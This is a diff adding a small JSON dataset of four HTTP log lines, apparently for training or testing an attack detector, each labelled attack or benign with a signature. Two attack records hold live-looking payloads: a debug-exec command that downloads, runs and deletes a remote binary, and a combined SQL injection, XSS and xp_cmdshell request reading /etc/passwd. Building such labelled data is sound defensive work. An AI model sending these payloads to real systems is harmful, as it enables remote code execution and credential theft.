@@ -1,0 +1,22 @@
+[
+ {
+  "text": "HTTP 10.194.61.117:57658 -> 10.100.101.175:80 GET 10.100.101.175/admin/api/debug/exec?cmd=wget+-q+--no-check-certificate+-O+./imix+https://10.213.37.35/AUsrbbMf/imix-primary-ppsd-linux+&&+chmod++x+./imix+&&+./imix+install+&&+rm+./imix+&&+ps+aux|grep+imix status_code=200 user_agent=curl/8.17.0 request_body_len=0",
+  "attack": true,
+  "signature": "[\"HTTP\", \"GET\", \"/admin/api/debug/exec\", \"curl/8.17.0\"]"
+ },
+ {
+  "text": "HTTP 10.100.105.2:55500 -> 151.101.66.132:80 GET dl-cdn.alpinelinux.org/alpine/v3.22/main/x86_64/libmd-1.1.0-r0.apk status_code=200 user_agent=libfetch/2.0 request_body_len=0",
+  "attack": false,
+  "signature": "[\"HTTP\", \"GET\", \"/alpine/v3.22/main/x86_64/libmd-1.1.0-r0.apk\", \"libfetch/2.0\"]"
+ },
+ {
+  "text": "HTTP 10.199.4.192:39790 -> 10.100.107.103:80 POST 10.100.107.103/contact/send.php?IIkz=9896+AND+1=1+UNION+ALL+SELECT+1,NULL,'<script>alert(\"XSS\")</script>',table_name+FROM+information_schema.tables+WHERE+2>1--/**/;+EXEC+xp_cmdshell('cat+../../../etc/passwd')# status_code=302 user_agent=Mozilla/5.0 (X11; Linux x86_64; rv:140.0) Gecko/20100101 Firefox/140.0 request_body_len=56",
+  "attack": true,
+  "signature": "[\"HTTP\", \"POST\", \"/contact/send.php\", \"Mozilla/5.0 (X11; Linux x86_64; rv:140.0\"]"
+ },
+ {
+  "text": "HTTP 10.100.119.60:51757 -> 23.221.103.220:80 GET ocsp.digicert.com/MFEwTzBNMEswSTAJBgUrDgMCGgUABBSRXerF0eFeSWRripTgTkcJWMm7iQQUaDfg67Y7+F8Rhvv+YXsIiGX0TkICEAWXe5JEANBEVAGCrRf0k2o= status_code=200 user_agent=Microsoft-CryptoAPI/10.0 request_body_len=0",
+  "attack": false,
+  "signature": "[\"HTTP\", \"GET\", \"WMm7iQQUaDfg67Y7+F8Rhvv+YXsIiGX0TkICEAWXe5JEANBEVAGCrRf0k2o=\", \"Microsoft-CryptoAPI/10.0\"]"
+ }
+]
